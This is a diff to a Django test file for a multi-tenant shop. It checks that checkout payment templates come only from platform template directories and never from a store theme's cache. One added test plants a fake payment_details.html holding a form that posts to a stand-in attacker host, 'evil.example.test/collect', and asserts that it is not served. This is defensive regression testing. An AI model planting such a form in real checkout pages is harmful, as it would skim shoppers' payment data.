@@ -10,6 +10,8 @@ import shutil
 import tempfile
 from pathlib import Path
 
+from django.template import engines
+from django.template.utils import get_app_template_dirs
 from django.test import override_settings
 from django.urls import reverse
 from django_tenants.test.client import TenantClient
@@ -17,6 +19,7 @@ from django_tenants.test.client import TenantClient
 from apps.catalogue.tests.utils import apparel_class
 from apps.dashboard.integrations import csp, zones
 from apps.dashboard.integrations.tests.test_store_theme_csp import ENFORCE, REPORT_ONLY, directives
+from apps.themes.cache import get_cache
 from apps.themes.models import TenantThemePin, ThemeVersion
 from apps.themes.tests import catalogue_theme as ct
 from apps.themes.tests.test_store_resolver import StoreResolverTestCase, unavailable
@@ -77,11 +80,17 @@ class PaymentPagesOnAStoreThemeTests(StoreResolverTestCase):
         return policy
 
     def platform_origins(self, response):
+        """The payment templates' origins, each under a platform template directory (the engine's DIRS or an app's
+        templates/), never under the theme cache."""
+        engine = engines['django'].engine
+        platform_dirs = [Path(d).resolve() for d in list(engine.dirs) + list(get_app_template_dirs('templates'))]
+        theme_cache = Path(get_cache().ensure(self.live)).resolve()
         origins = {t.origin.template_name: t.origin.name for t in response.templates if t.origin}
         for name in PAYMENT_TEMPLATES:
             if name in origins:
-                self.assertTrue(origins[name].endswith('/templates/' + name), (name, origins[name]))
-                self.assertNotIn('acme-test', origins[name])
+                origin = Path(origins[name]).resolve()
+                self.assertFalse(origin.is_relative_to(theme_cache), (name, origin))
+                self.assertTrue(any(origin == d / name for d in platform_dirs), (name, origin))
         return origins
 
     def test_payment_details_and_preview_use_platform_templates_no_store_assets_and_the_payment_policy(self):
@@ -111,3 +120,16 @@ class PaymentPagesOnAStoreThemeTests(StoreResolverTestCase):
         self.assertTrue(linked, 'the hostile layout rendered')  # the store layout is in the chain...
         self.platform_origins(response)
         self.assert_payment_policy(response)  # ...and the browser may load none of it
+
+    def test_a_payment_template_planted_in_the_theme_cache_is_never_served(self):
+        # Bypasses the lint entirely: the file is written straight into the pinned version's cache folder.
+        folder = Path(get_cache().ensure(self.live))
+        planted = folder / 'templates/oscar/checkout/payment_details.html'
+        planted.parent.mkdir(parents=True, exist_ok=True)
+        planted.write_text('ACME-TEST-PLANTED <form action="https://evil.example.test/collect"></form>')
+        self.addCleanup(planted.unlink, missing_ok=True)
+        response = self.get('checkout:payment-details')
+        self.assertNotIn('ACME-TEST-PLANTED', response.content.decode())
+        origins = self.platform_origins(response)
+        self.assertIn('oscar/checkout/payment_details.html', origins)
+        self.assert_payment_policy(response)
